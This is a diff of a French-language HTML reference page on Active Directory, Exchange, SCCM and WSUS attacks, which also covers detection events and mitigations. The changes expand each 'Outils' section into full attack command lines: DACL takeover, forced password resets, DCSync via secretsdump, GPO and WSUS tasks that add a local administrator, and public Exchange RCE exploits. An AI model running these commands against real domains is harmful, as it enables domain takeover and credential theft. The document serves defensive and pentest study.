     <article class="ad-panneau" role="tabpanel" id="ad-p-writeowner-writedacl" aria-label="WriteOwner puis WriteDACL" data-panneau="writeowner-writedacl">
       <h2>WriteOwner puis WriteDACL</h2>
@@ -1759,8 +1793,9 @@
       <div class="ad-point"><strong>5136</strong> sur <code>nTSecurityDescriptor</code>.</div>
       <div class="ad-point"><strong>Parade</strong> : auditer les droits de type WriteOwner / WriteDACL et les retirer ; BloodHound en repère la plupart.</div>
       <h3>Outils</h3>
-      <div class="ad-point">PowerView <code>Set-DomainObjectOwner</code> puis <code>Add-DomainObjectAcl -Rights All</code></div>
-      <div class="ad-point"><code>impacket-owner.py</code> et <code>impacket-dacledit.py</code></div>
+      <div class="ad-point">PowerView <code>Set-DomainObjectOwner -Identity SRV01 -OwnerIdentity utilisateur -Verbose</code> puis, une fois propriétaire, <code>Add-DomainObjectAcl -TargetIdentity SRV01 -PrincipalIdentity utilisateur -Rights All -Verbose</code> ; BloodyAD <code>add genericAll SRV01 utilisateur</code>.</div>
+      <div class="ad-point"><code>impacket-owneredit -action write -target 'CN=SRV01,OU=Serveurs,DC=domaine,DC=lab' -new-owner utilisateur domaine.lab/utilisateur:motdepasse@<span class="ad-a"></span>10.0.0.10</code> puis <code>impacket-dacledit -action write -target 'CN=SRV01,OU=Serveurs,DC=domaine,DC=lab' -principal utilisateur -rights FullControl domaine.lab/utilisateur:motdepasse@<span class="ad-a"></span>10.0.0.10</code> (<code>-rights DCSync</code> pour viser le domaine).</div>
+      <div class="ad-point">Traçabilité : <code>impacket-dacledit -action backup -file save.txt …</code> avant, <code>-action restore -file save.txt</code> après ; <code>-rights-guid</code> pour un droit précis, <code>-inheritance</code> pour la descendance.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-genericall-utilisateur" aria-label="GenericAll sur un utilisateur" data-panneau="genericall-utilisateur">
       <h2>GenericAll sur un utilisateur</h2>
@@ -1782,8 +1817,9 @@
       <div class="ad-point"><strong>4724</strong> (réinitialisation par un tiers) pour le chemin mot de passe.</div>
       <div class="ad-point"><strong>Parade</strong> : revoir les délégations de droits, surveiller ces attributs.</div>
       <h3>Outils</h3>
-      <div class="ad-point">PowerView <code>Set-DomainUserPassword</code> (LDAPS), <code>Set-DomainObject</code></div>
-      <div class="ad-point"><code>pywhisker</code>, <code>targetedKerberoast</code></div>
+      <div class="ad-point">Mot de passe (LDAPS ou droit étendu) : PowerView <code>Set-DomainUserPassword -Identity cible -AccountPassword (ConvertTo-SecureString 'NouveauMdp1!' -AsPlainText -Force) -Verbose</code> ; BloodyAD <code>bloodyAD -H 10.0.0.10 -d domaine.lab -u utilisateur -p mdp set password cible 'NouveauMdp1!'</code>.</div>
+      <div class="ad-point">Kerberoasting ciblé : <code>Set-DomainObject cible -Set @{serviceprincipalname='fake/meme'}</code> puis <code>impacket-GetUserSPNs domaine.lab/utilisateur:motdepasse -dc-ip 10.0.0.10 -request-user cible -outputfile cible.txt</code>, et <code>Set-DomainObject cible -Clear serviceprincipalname</code> ; <code>targetedKerberoast.py -d domaine.lab -u utilisateur -p motdepasse --request-user cible</code> fait les trois.</div>
+      <div class="ad-point">Shadow Credentials : <code>pywhisker -d domaine.lab -u utilisateur -p motdepasse --target cible --add</code> (fiche dédiée) ; <code>impacket-dacledit -action write -target cible -principal utilisateur -rights ResetPassword</code> pour un reset durable.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-exchange-windows-permissions" aria-label="Exchange Windows Permissions" data-panneau="exchange-windows-permissions">
       <h2>Exchange Windows Permissions</h2>
@@ -1805,8 +1841,8 @@
       <div class="ad-point"><strong>5136</strong> sur la DACL du domaine.</div>
       <div class="ad-point"><strong>Parade</strong> : vider ces groupes des comptes humains, surveiller leurs membres, patcher Exchange.</div>
       <h3>Outils</h3>
-      <div class="ad-point">PowerView <code>Add-DomainObjectAcl -TargetDomain -PrincipalIdentity utilisateur -Rights DCSync</code></div>
-      <div class="ad-point"><code>ntlmrelayx.py --escalate-user utilisateur</code> — accorde les droits DCSync après un relais</div>
+      <div class="ad-point">Depuis un compte de « Exchange Windows Permissions » (ou SYSTEM sur un serveur Exchange) : PowerView <code>Add-DomainObjectAcl -TargetIdentity 'DC=domaine,DC=lab' -PrincipalIdentity utilisateur -Rights DCSync -Verbose</code> — le groupe a <code>WriteDacl</code> sur le domaine, d&rsquo;où l&rsquo;octroi de DCSync ; puis <code>impacket-secretsdump -just-dc domaine.lab/utilisateur:motdepasse@<span class="ad-a"></span>10.0.0.10</code>.</div>
+      <div class="ad-point">Par relais (compte machine d&rsquo;Exchange, via PrivExchange ou <code>printerbug.py</code>) : <code>ntlmrelayx.py -t ldap://dc01.domaine.lab --escalate-user utilisateur --no-dump --no-acl</code> — ajoute l&rsquo;utilisateur à « Exchange Windows Permissions » puis lui accorde DCSync.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-badsuccessor" aria-label="BadSuccessor" data-panneau="badsuccessor">
       <h2>BadSuccessor</h2>
@@ -1829,9 +1865,10 @@
       <div class="ad-point"><strong>2946</strong> dans le journal « Directory Service » : récupération de clé dMSA par un appelant SID <code>S-1-5-7</code> (anonyme) — très suspect.</div>
       <div class="ad-point"><strong>Parade</strong> : patcher (CVE-2025-53779), restreindre la création de dMSA, auditer les droits sur les OU.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>Rubeus asktgs /dmsa /user:administrateur /target:… /opsec</code></div>
-      <div class="ad-point"><code>impacket-getST -dmsa</code> (branche master)</div>
-      <div class="ad-point"><code>SharpSuccessor</code> (Akamai) — création du dMSA et du lien</div>
+      <div class="ad-point"><code>Rubeus.exe asktgs /dmsa /opsec /service:krbtgt/domaine.lab /targetuser:dmsa-pirate$ /ticket:&lt;TGT_de_la_session&gt; /ptt</code> (DC en Windows Server 2025) — puis <code>asktgs /dmsa /opsec /service:cifs/dc01.domaine.lab /targetuser:dmsa-pirate$ /ptt</code> pour un ticket de service de l&rsquo;admin ; <code>/opsec</code> demande d&rsquo;abord le ticket du dMSA lui-même.</div>
+      <div class="ad-point"><code>impacket-badsuccessor -action add -target-account administrateur -principals-allowed utilisateur -dc-ip 10.0.0.10 domaine.lab/utilisateur:motdepasse</code> (Impacket ≥ 0.13) — crée un dMSA dont <code>msDS-ManagedAccountPrecededByLink</code> pointe sur l&rsquo;admin ; <code>-action search -dns-hostname dc01.domaine.lab</code> liste les dMSA existantes, <code>-action delete -dmsa-name dMSA-xyz$</code> efface.</div>
+      <div class="ad-point">SharpSuccessor (logangoins) : <code>SharpSuccessor.exe add /impersonate:Administrateur /path:'ou=Comptes,dc=domaine,dc=lab' /account:utilisateur /name:dmsa-pirate</code> — crée le dMSA et <code>msDS-ManagedAccountPrecededByLink</code> (droit de créer dans l&rsquo;OU), puis <code>Rubeus.exe tgtdeleg /nowrap</code> fournit le TGT pour <code>asktgs</code>.</div>
+      <div class="ad-point">Récupérer la clé du dMSA (<code>nxc ldap 10.0.0.10 -u utilisateur -p motdepasse --gmsa</code> donne son hash NT), puis <code>impacket-getST -dmsa -spn cifs/dc01.domaine.lab -impersonate administrateur -dc-ip 10.0.0.10 'domaine.lab/dMSA-xyz$' -hashes :&lt;hash&gt;</code> — le KDC joint la clé du compte précédé et signe un ticket pour l&rsquo;admin.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-gpo-abuse" aria-label="GPO détournée" data-panneau="gpo-abuse">
       <h2>GPO détournée</h2>
@@ -1853,8 +1890,8 @@
       <div class="ad-point"><strong>4698</strong> (tâche planifiée créée) et <strong>4688</strong> sur les postes.</div>
       <div class="ad-point"><strong>Parade</strong> : droits sur les GPO réservés aux admins GPO, audit de SYSVOL, <code>gpupdate</code> surveillé après incident.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>SharpGPOAbuse --AddComputerTask --TaskName t --Author ADMIN --Command cmd.exe --Arguments /c payload --GPOName GPO-VULN</code></div>
-      <div class="ad-point"><code>pyGPOAbuse.py --addcomputertask --taskname t --cmd payload --gpo GPO-VULN</code></div>
+      <div class="ad-point"><code>SharpGPOAbuse.exe --AddComputerTask --TaskName 'Update' --Author 'DOMAINE\Administrateur' --Command 'cmd.exe' --Arguments '/c net localgroup administrators utilisateur /add' --GPOName 'GPO-VULN'</code> — autres modes : <code>--AddLocalAdmin --UserAccount utilisateur --GPOName …</code>, <code>--AddUserRights --UserRights SeTakeOwnershipPrivilege --UserAccount …</code> ; <code>--FilterEnabled --TargetDnsName srv01.domaine.lab</code> pour un seul poste.</div>
+      <div class="ad-point"><code>python3 pygpoabuse.py domaine.lab/utilisateur:motdepasse -gpo-id &lt;GUID_de_la_GPO&gt; -dc-ip 10.0.0.10 -taskname SecurityUpdate -command 'net user pirate MotDePasse1! /add &amp;&amp; net localgroup administrators pirate /add' -filter-enabled -target-dns-name srv01.domaine.lab</code> ; <code>--cleanup</code> retire la tâche ; <code>-gpo-name 'GPO-VULN'</code> à la place du GUID.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-extrasid" aria-label="ExtraSID (enfant vers parent)" data-panneau="extrasid">
       <h2>ExtraSID (enfant vers parent)</h2>
@@ -1877,7 +1914,7 @@
       <div class="ad-point"><strong>Parade</strong> : traiter chaque domaine de la forêt comme Tier 0 — un enfant compromis, c&rsquo;est toute la forêt.</div>
       <h3>Outils</h3>
       <div class="ad-point">mimikatz <code>kerberos::golden /domain:enfant.lab /sid:S-1-5-21-… /sids:S-1-5-21-&lt;parent&gt;-512 /rc4:&lt;hash&gt; /user:utilisateur /ptt</code></div>
-      <div class="ad-point">Impacket <code>raisechild.py</code></div>
+      <div class="ad-point"><code>impacket-raiseChild -target-exec 10.0.0.10 domaine-enfant.lab/utilisateur:motdepasse@<span class="ad-a"></span>10.0.0.20</code> — extrait la clé de confiance et le hash <code>krbtgt</code> du parent, forge un Golden Ticket parent (<code>*-administrator.ccache</code>) ; <code>-target-exec</code> ouvre un shell sur le DC parent indiqué.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-trust-ticket" aria-label="Trust Ticket" data-panneau="trust-ticket">
       <h2>Trust Ticket</h2>
@@ -1898,8 +1935,8 @@
       <div class="ad-point"><strong>4769</strong> dans le parent pour un compte sans demande de TGT locale.</div>
       <div class="ad-point"><strong>Parade</strong> : réinitialiser les clés de confiance deux fois, filtre de SID, confiances sélectives plutôt que forêt entière.</div>
       <h3>Outils</h3>
-      <div class="ad-point">mimikatz <code>kerberos::golden /domain:enfant.lab /target:parent.lab /rc4:&lt;hash&gt; /user:utilisateur /service:krbtgt /sid:S-1-5-21-… /sids:…</code></div>
-      <div class="ad-point">Rubeus <code>asktgs</code> avec le TGT inter-domaine forgé.</div>
+      <div class="ad-point">mimikatz <code>kerberos::golden /domain:enfant.lab /sid:S-1-5-21-…-enfant /sids:S-1-5-21-…-parent-519 /rc4:&lt;clé_de_confiance&gt; /user:utilisateur /service:krbtgt /target:parent.lab /ticket:confiance.kirbi</code> — <code>/sids:</code> ajoute les Enterprise Admins du parent dans le PAC ; <code>/rc4:</code> est la clé du compte de confiance <code>ENFANT$</code> (<code>lsadump::trust /patch</code> sur un DC enfant).</div>
+      <div class="ad-point"><code>Rubeus.exe asktgs /ticket:confiance.kirbi /service:cifs/dc01.parent.lab /ptt</code> (ou <code>/altservice:ldap,host</code>) ; Impacket <code>raiseChild.py</code> automatise toute la chaîne (fiche ExtraSID).</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-proxylogon" aria-label="ProxyLogon" data-panneau="proxylogon">
       <h2>ProxyLogon</h2>
@@ -1920,7 +1957,8 @@
       <div class="ad-point">Fichiers <code>.aspx</code> inattendus dans les répertoires web d&rsquo;Exchange ; requêtes avec l&rsquo;en-tête <code>X-BEResource</code>.</div>
       <div class="ad-point"><strong>Parade</strong> : patcher, ne pas exposer Exchange directement, proxy filtrant.</div>
       <h3>Outils</h3>
-      <div class="ad-point">PoC publics multiples depuis mars 2021 — citer des PoC vérifiés uniquement ; fiche de compréhension.</div>
+      <div class="ad-point"><code>python proxylogon.py primary administrateur@<span class="ad-a"></span>domaine.lab</code> (hausec/ProxyLogon, d&rsquo;après le PoC de testanull) — SSRF (CVE-2021-26855), écriture de fichier (26858), RCE (27065) ; Metasploit <code>exploit/windows/http/exchange_proxylogon_rce</code> et <code>auxiliary/gather/exchange_proxylogon_collector</code>.</div>
+      <div class="ad-point">Cible : Exchange 2013/2016/2019 sans les correctifs de mars 2021 ; n&rsquo;importe quelle boîte sert de relais SSRF, l&rsquo;admin n&rsquo;est pas requis.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-proxyshell" aria-label="ProxyShell" data-panneau="proxyshell">
       <h2>ProxyShell</h2>
@@ -1941,7 +1979,8 @@
       <div class="ad-point">Requêtes avec <code>Autodiscover.json</code> dans l&rsquo;URL ; exports de messages inattendus.</div>
       <div class="ad-point"><strong>Parade</strong> : patcher, surveiller les répertoires web.</div>
       <h3>Outils</h3>
-      <div class="ad-point">PoC publics depuis juillet 2021 — fiche de compréhension.</div>
+      <div class="ad-point"><code>python3 exchange_proxyshell.py -u https://exchange01.domaine.lab</code> (horizon3ai/proxyshell) — énumération des boîtes (CVE-2021-34473), préparation de la boîte (34523), exécution via PowerShell (31207) ; Metasploit <code>exploit/windows/http/exchange_proxyshell_rce</code>.</div>
+      <div class="ad-point">Cible : Exchange sans les correctifs d&rsquo;avril et juillet 2021 ; le jeton <code>LegacyDN</code>/SID d&rsquo;une boîte quelconque suffit pour démarrer.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-proxynotshell" aria-label="ProxyNotShell &amp; OWASSRF" data-panneau="proxynotshell">
       <h2>ProxyNotShell &amp; OWASSRF</h2>
@@ -1963,8 +2002,8 @@
       <div class="ad-point">Fichiers <code>.aspx</code> inattendus dans <code>FrontEnd\HttpProxy\</code> — webshells classiques.</div>
       <div class="ad-point"><strong>Parade</strong> : correctifs de novembre 2022, règles de réécriture d&rsquo;URL en attendant, ECP/OWA non exposés à Internet.</div>
       <h3>Outils</h3>
-      <div class="ad-point">PoC publics ProxyNotShell / OWASSRF, webshell en <code>.aspx</code> déposé via la SSRF.</div>
-      <div class="ad-point">Vérification d&rsquo;exposition : page <code>/owa/</code> accessible depuis Internet = à surveiller.</div>
+      <div class="ad-point"><code>python poc_aug3.py exchange01.domaine.lab utilisateur motdepasse 'whoami'</code> (testanull/ProxyNotShell-PoC) — SSRF autodiscover (CVE-2022-41040) puis RCE PowerShell (41082) ; OWASSRF : <code>python poc.py -H https://exchange01.domaine.lab -u utilisateur -p motdepasse -c cmd.txt</code> (balki97).</div>
+      <div class="ad-point">Metasploit <code>exploit/windows/http/exchange_proxynotshell_rce</code> (<code>USERNAME</code>, <code>PASSWORD</code>, <code>DOMAIN</code>, <code>EemsBypass</code>) ; exposition : <code>/autodiscover/autodiscover.json?@foo.com/mapi/nspi/?&amp;Email=autodiscover/autodiscover.json%3f@<span class="ad-a"></span>foo.com</code> qui répond 200.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-applicationimpersonation" aria-label="Rôle ApplicationImpersonation" data-panneau="applicationimpersonation">
       <h2>Rôle ApplicationImpersonation</h2>
@@ -1986,8 +2025,8 @@
       <div class="ad-point">Journaux IIS/EWS : volume d&rsquo;appels <code>ExchangeImpersonation</code> par application, à comparer aux usages légitimes.</div>
       <div class="ad-point"><strong>Parade</strong> : scoper le rôle (CustomResourceScope), révoquer les attributions dormantes, comptes d&rsquo;app dédiés et MFA.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>Get-ManagementRoleAssignment -Role ApplicationImpersonation | fl RoleAssignee</code> (audit).</div>
-      <div class="ad-point">Lecture via EWS : bibliothèque <code>exchangelib</code> avec emprunt d&rsquo;identité.</div>
+      <div class="ad-point">Accorder (droit Exchange admin) : <code>New-ManagementRoleAssignment -Name 'Impersonation' -Role ApplicationImpersonation -User utilisateur</code> ; <code>Get-ManagementRoleAssignment -Role ApplicationImpersonation -GetEffectiveUsers | Format-Table Name,RoleAssigneeName,DisplayName</code> révèle qui peut emprunter qui.</div>
+      <div class="ad-point">Emprunter via EWS avec <code>exchangelib</code> : <code>Configuration(credentials=Credentials('DOMAINE\\utilisateur', 'mdp'), auth_type=NTLM, server='exchange.domaine.lab')</code> puis <code>Account(primary_smtp_address='cible@<span class="ad-a"></span>domaine.lab', config=cfg, access_type=IMPERSONATION, autodiscover=False)</code> ; <code>account.inbox.all().order_by('-datetime_received')[:10]</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-sccm-pxe" aria-label="PXE : secrets dans les images" data-panneau="sccm-pxe">
       <h2>PXE : secrets dans les images</h2>
@@ -2009,9 +2048,9 @@
       <div class="ad-point">Téléchargements TFTP depuis des hôtes inconnus.</div>
       <div class="ad-point"><strong>Parade</strong> : mot de passe PXE, secrets retirés des variables, compte NAA limité.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>pxethief.py</code> (MWR / Christopher Panayi) — options 1 à 5, hashcat en compagnie</div>
-      <div class="ad-point"><code>pxethiefy</code>, <code>SharpPXE</code>, <code>SCCMSecrets.py</code> (Synacktiv)</div>
-      <div class="ad-point">Référence de conf : <strong>Misconfiguration-Manager</strong> (CRED-1)</div>
+      <div class="ad-point"><code>python pxethief.py 1</code> (MWR-CyberSec/PXEThief) — écoute le DHCP PXE et récupère les variables ; options <code>2 &lt;IP_DP&gt;</code>, <code>3 &lt;fichier_vars&gt; &lt;mdp&gt;</code>, <code>5 &lt;fichier_vars&gt;</code> (hash pour hashcat), <code>6 &lt;guid&gt; &lt;cert&gt;</code>.</div>
+      <div class="ad-point"><code>python3 SCCMSecrets.py policies -mp http://mp01.domaine.lab -u 'pc01$' -p motdepasse -cn test</code> (Synacktiv, depuis un compte machine enregistré) ; <code>SCCMSecrets.py files -dp http://dp01.domaine.lab -u utilisateur -p motdepasse --extensions '.ps1,.xml'</code> pour les paquets.</div>
+      <div class="ad-point"><code>Import-Module PowerPxe ; Get-PXEcreds -InterfaceAlias Ethernet</code> (wavestone-cdt) ; Metasploit <code>auxiliary/admin/sccm/get_naa_credentials</code>. Référence de conf : <strong>Misconfiguration-Manager</strong> (CRED-1).</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-sccm-client-push" aria-label="Client push install" data-panneau="sccm-client-push">
       <h2>Client push install</h2>
@@ -2033,10 +2072,10 @@
       <div class="ad-point">Faux DDR : écritures de découverte inhabituelles.</div>
       <div class="ad-point"><strong>Parade</strong> : correctif KB15599094, désactiver NTLM pour le client push, signature SMB, MAQ à 0.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>SharpSCCM invoke client-push -th hôte-attaquant</code></div>
-      <div class="ad-point"><code>ntlmrelayx.py --no-smb-server -socks</code> puis client MSSQL via SOCKS</div>
-      <div class="ad-point"><code>sccmhunter</code> pour la reconnaissance et l&rsquo;attaque SCCM</div>
-      <div class="ad-point">Référence : SpecterOps, « SCCM Site Takeover » (Chris Thompson, 2023)</div>
+      <div class="ad-point"><code>SharpSCCM.exe invoke client-push -t cible.domaine.lab</code> depuis un client compromis — le serveur de site s&rsquo;authentique vers l&rsquo;attaquant avec son compte machine (<code>-a</code> compte alternatif, <code>-c</code> certificat, <code>-i</code> client-id).</div>
+      <div class="ad-point">Côté réception : <code>ntlmrelayx.py -t ldap://dc01.domaine.lab --delegate-access --no-dump</code> (RBCD sur le serveur de site) ou <code>-t smb://sitesrv01.domaine.lab -smb2support</code> quand la signature n&rsquo;est pas exigée ; <code>-socks</code> pour garder la session.</div>
+      <div class="ad-point">Sans SharpSCCM : <code>sccmhunter.py http -u administrateur -p motdepasse -d domaine.lab -dc-ip 10.0.0.10 -auto</code> ; Metasploit <code>auxiliary/admin/sccm/get_naa_credentials</code>.</div>
+      <div class="ad-point">Référence : SpecterOps, « SCCM Site Takeover » (Chris Thompson, 2023).</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-sccm-naa" aria-label="NAA et secrets de stratégie" data-panneau="sccm-naa">
       <h2>NAA et secrets de stratégie</h2>
@@ -2058,9 +2097,9 @@
       <div class="ad-point">Lectures WMI de <code>root\ccm\policy</code> par des processus inattendus.</div>
       <div class="ad-point"><strong>Parade</strong> : supprimer le NAA (certificat client / PKI HTTP(S)), pas de secret dans les variables.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>SharpSCCM get secrets</code></div>
-      <div class="ad-point"><code>SharpDPAPI secrets</code></div>
-      <div class="ad-point"><code>sccmwtf</code> (xpn) — extraction NAA</div>
+      <div class="ad-point"><code>SharpSCCM.exe get secrets</code> (= <code>get naa</code>) depuis un client avec son compte machine — lit la stratégie et le secret NAA ; <code>get secrets -r nouveauposte -u 'pc01$' -p &lt;mdp&gt;</code> avec les identifiants d&rsquo;un compte enregistré.</div>
+      <div class="ad-point">Local, en SYSTEM : <code>SharpSCCM.exe local secrets -m wmi</code> (ou <code>-m disk</code>) — la <code>PolicySecrets</code> NAA dans <code>root\ccm\policy\machine\actualconfig</code> ; SharpDPAPI n&rsquo;a pas de sous-commande <code>secrets</code> : <code>SharpDPAPI.exe machinetriage /pvk:key.pvk</code> pour les blobs voisins.</div>
+      <div class="ad-point"><code>sccmhunter.py smb -u administrateur -p motdepasse -d domaine.lab -dc-ip 10.0.0.10 -save</code> collecte les secrets de stratégie sur les clients ; Metasploit <code>auxiliary/admin/sccm/get_naa_credentials</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-sccm-adminservice" aria-label="AdminService &amp; relais NTLM" data-panneau="sccm-adminservice">
       <h2>AdminService &amp; relais NTLM</h2>
@@ -2082,8 +2121,9 @@
       <div class="ad-point">Relais : connexion NTLM d&rsquo;un ordinateur vers l&rsquo;AdminService, sans outil d&rsquo;administration derrière.</div>
       <div class="ad-point"><strong>Parade</strong> : SMB signing appliqué, restreindre l&rsquo;AdminService, audit des créations d&rsquo;application (ConfigMgr audit).</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>SharpSCCM get secret</code> et interactions AdminService ; relais avec <code>ntlmrelayx</code> vers l&rsquo;AdminService.</div>
-      <div class="ad-point">Énumération : <code>SharpSCCM get site-info -dc IP</code> pour repérer le site.</div>
+      <div class="ad-point">Énumération : <code>SharpSCCM.exe get site-info -d domaine.lab</code> depuis un client, ou <code>sccmhunter.py find -u utilisateur -p motdepasse -d domaine.lab -dc-ip 10.0.0.10</code> puis <code>sccmhunter.py show -all</code> (LDAP : site, points de gestion, comptes).</div>
+      <div class="ad-point">Relais vers l&rsquo;AdminService : <code>ntlmrelayx.py -t https://mp01.domaine.lab/CCM_Proxy_ServerAuth --smb2support</code>, puis coercition d&rsquo;un compte de client (<code>SharpSCCM.exe invoke client-push -t cible.domaine.lab</code>) ; <code>sccmhunter.py admin -u administrateur -p motdepasse -ip 10.0.0.20</code> énumère via l&rsquo;AdminService.</div>
+      <div class="ad-point">Exécution avec un compte de client (NAA ou compte machine) : <code>SharpSCCM.exe exec -d CIBLE -p payload.exe -s</code> via l&rsquo;AdminService ; <code>sccmhunter.py http -u … -p … -d … -dc-ip … -auto</code> prend le contrôle du compte de push.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-sauvegardes-ntds" aria-label="Restaurer la base AD" data-panneau="sauvegardes-ntds">
       <h2>Restaurer la base AD</h2>
@@ -2127,7 +2167,7 @@
       <div class="ad-point"><strong>5145</strong> depuis le serveur SQL vers un hôte inattendu ; activation de <code>xp_cmdshell</code> (<strong>15457</strong>).</div>
       <div class="ad-point"><strong>Parade</strong> : droits SQL minimaux, liens configurés avec des comptes dédiés, <code>xp_cmdshell</code> désactivé.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>impacket-mssqlclient domaine/utilisateur:motdepasse@</code> — connecteur MSSQL d&rsquo;Impacket</div>
+      <div class="ad-point"><code>impacket-mssqlclient -windows-auth domaine.lab/utilisateur:motdepasse@<span class="ad-a"></span>10.0.0.30</code> — puis <code>enable_xp_cmdshell</code> et <code>xp_cmdshell whoami</code> ; <code>-port</code> pour une instance nommée, <code>-db</code> pour la base, <code>-show</code> pour lister les bases, <code>-file</code> pour exécuter un batch.</div>
       <div class="ad-point">SQLRecon</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-wsus" aria-label="WSUS" data-panneau="wsus">
@@ -2151,7 +2191,9 @@
       <div class="ad-point">Correctifs inconnus installés ; trafic WSUS hors ports 8530/8531 attendus.</div>
       <div class="ad-point"><strong>Parade</strong> : WSUS en HTTPS avec épingle de certificat, migrer hors WSUS (déprécié).</div>
       <h3>Outils</h3>
-      <div class="ad-point">PyWSUS (GoSecure), WSUSpect Proxy</div>
+      <div class="ad-point">SharpWSUS (nettitude) : <code>SharpWSUS.exe locate</code> repère le serveur WSUS (HTTP par défaut), <code>SharpWSUS.exe inspect</code> liste les mises à jour et les groupes.</div>
+      <div class="ad-point"><code>SharpWSUS.exe create /payload:'C:\Users\Public\psexec.exe' /args:'-accepteula -s -d cmd.exe /c &quot;net user pirate MotDePasse1! /add &amp;&amp; net localgroup administrators pirate /add&quot;' /title:'Mise à jour' /kb:500123 /rating:Important</code> puis <code>approve /updateid:&lt;GUID&gt; /computername:cible.domaine.lab /groupname:'Cible'</code>, <code>check /updateid:&lt;GUID&gt; /computername:cible.domaine.lab</code>, et <code>delete /updateid:&lt;GUID&gt; /computername:cible.domaine.lab</code> pour nettoyer.</div>
+      <div class="ad-point">PyWSUS (GoSecure) : <code>python pywsus.py -H 0.0.0.0 -p 8530 -c '/accepteula /s calc.exe' -e PsExec64.exe</code> — MITM à faire à part, payload signé Microsoft ; <code>wsuspect_proxy.py</code> (pdjstone) en proxy injectant ; Metasploit <code>exploit/windows/http/wsus_deserialization_rce</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-pass-the-hash" aria-label="Pass-the-Hash" data-panneau="pass-the-hash">
       <h2>Pass-the-Hash</h2>
@@ -2172,8 +2214,8 @@
       <div class="ad-point"><strong>4624</strong> de type 3 en NTLM pour un compte qui n&rsquo;utilise jamais NTLM ; <strong>4776</strong> depuis un hôte inattendu.</div>
       <div class="ad-point"><strong>Parade</strong> : Credential Guard, Restricted Admin pour RDP, comptes admin locaux uniques (LAPS), désactivation progressive de NTLM.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>impacket-psexec -hashes :&lt;hash&gt; administrateur dc01.domaine.lab</code></div>
-      <div class="ad-point"><code>crackmapexec smb 10.0.0.10 -u administrateur -H &lt;hash&gt;</code></div>
+      <div class="ad-point"><code>impacket-psexec -hashes :&lt;hash&gt; domaine/administrateur@<span class="ad-a"></span>10.0.0.10</code> — LMHASH vide, cible dans la chaîne d&rsquo;identité ; <code>impacket-wmiexec</code> et <code>impacket-smbexec</code> sur la même syntaxe.</div>
+      <div class="ad-point"><code>nxc smb 10.0.0.10 -u administrateur -H &lt;hash&gt;</code> — confirme où le hash marche (<code>-d domaine.lab</code> si besoin), puis <code>--sam</code>, <code>--lsa</code>, <code>--ntds</code> pour collecter.</div>
       <div class="ad-point">mimikatz <code>sekurlsa::pth /user:administrateur /ntlm:&lt;hash&gt;</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-pass-the-ticket" aria-label="Pass-the-Ticket" data-panneau="pass-the-ticket">
@@ -2197,7 +2239,7 @@
       <h3>Outils</h3>
       <div class="ad-point">mimikatz <code>kerberos::ptt ticket.kirbi</code></div>
       <div class="ad-point"><code>Rubeus ptt /ticket:ticket.kirbi</code></div>
-      <div class="ad-point">Côté Linux : <code>export KRB5CCNAME=ticket.ccache</code></div>
+      <div class="ad-point">Côté Linux : <code>export KRB5CCNAME=ticket.ccache</code> puis n&rsquo;importe quel outil Impacket avec <code>-k -no-pass</code>, par exemple <code>impacket-psexec -k -no-pass domaine.lab/administrateur@<span class="ad-a"></span>srv01.domaine.lab</code> — avec <code>-k</code>, la cible doit être le <strong>nom complet</strong> de la machine, pas son IP.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-pass-the-certificate" aria-label="Pass-the-Certificate" data-panneau="pass-the-certificate">
       <h2>Pass-the-Certificate</h2>
@@ -2215,8 +2257,9 @@
       <div class="ad-point"><strong>Butin</strong> : le TGT du compte, et son hash NTLM (« UnPAC the hash ») si le compte autorise encore RC4.</div>
       <div class="ad-point">Variante <strong>Schannel</strong> : LDAPS, RDP ou IIS avec le certificat, quand PKINIT n&rsquo;est pas possible.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>certipy auth -pfx admin.pfx -dc-ip 10.0.0.10</code></div>
-      <div class="ad-point">Côté Linux : <code>getnthash.py -key-of-key domaine/administrateur -pfx admin.pfx</code></div>
+      <div class="ad-point"><code>certipy auth -pfx administrateur.pfx -dc-ip 10.0.0.10</code> — PKINIT : hash NT et ticket (<code>export KRB5CCNAME=administrateur.ccache</code>) ; <code>-ldap-shell</code> pour Schannel.</div>
+      <div class="ad-point">PKINITtools : <code>gettgtpkinit.py -cert-pfx administrateur.pfx -pfx-pass '' domaine.lab/administrateur administrateur.ccache</code> puis <code>getnthash.py domaine.lab/administrateur -key &lt;clé_AS-REP&gt;</code> ; Impacket seul : <code>getTGT.py -cert-pfx administrateur.pfx -pfx-pass '' -dc-ip 10.0.0.10 domaine.lab/administrateur</code>.</div>
